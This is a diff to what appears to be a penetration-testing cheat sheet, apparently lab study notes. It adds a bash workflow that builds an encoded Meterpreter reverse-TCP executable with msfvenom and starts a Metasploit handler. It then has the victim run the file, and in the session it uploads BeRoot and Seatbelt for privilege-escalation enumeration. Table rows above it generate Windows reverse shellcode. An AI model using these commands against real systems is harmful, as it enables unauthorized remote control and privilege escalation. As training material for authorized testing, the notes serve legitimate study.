@@ -111,4 +111,32 @@ run vnc
 | `/usr/share/metasploit-framework/tools/exploit/pattern_offset.rb -l 11900 -q 386F4337` | Finding offset. |
 | `/usr/share/metasploit-framework/tools/exploit/nasm_shell.rb` | Convert assembly language into hex code. |
 | `msfvenom -p windows/shell_reverse_tcp LHOST=[Local IP Address] LPORT=[Listening Port] EXITFUNC=thread -f c -a x86 -b "\x00"` | Generate Windows shell code. |
-| `msfvenom -p windows/meterpreter/reverse_tcp --platform windows -a x86 -e x86/shikata_ga_nai -b "\x00" LHOST=10.10.1.13 -f exe > /home/attacker/Desktop/Exploit.exe` | Create a malicious Windows executable file. |
+
+```bash
+# Create a malicious Windows executable file.
+msfvenom -p windows/meterpreter/reverse_tcp --platform windows -a x86 -e x86/shikata_ga_nai -b "\x00" LHOST=10.10.1.13 -f exe > /home/attacker/Desktop/Exploit.exe
+
+# Run Metasploit
+msfconsole
+use exploit/multi/handler
+set payload windows/meterpreter/reverse_tcp
+set LHOST 10.10.1.13
+exploit -j -z
+
+# Upload Exploit.exe to Windows and run it
+
+# Back to Metasploit
+sessions -i 1
+getuid
+
+upload /home/attacker/Desktop/BeRoot/beRoot.exe
+shell
+beRoot.exe
+
+upload /home/attacker/Desktop/Seatbelt.exe
+shell
+Seatbelt.exe -group=system
+Seatbelt.exe -group=user
+Seatbelt.exe -group=misc
+exit
+```
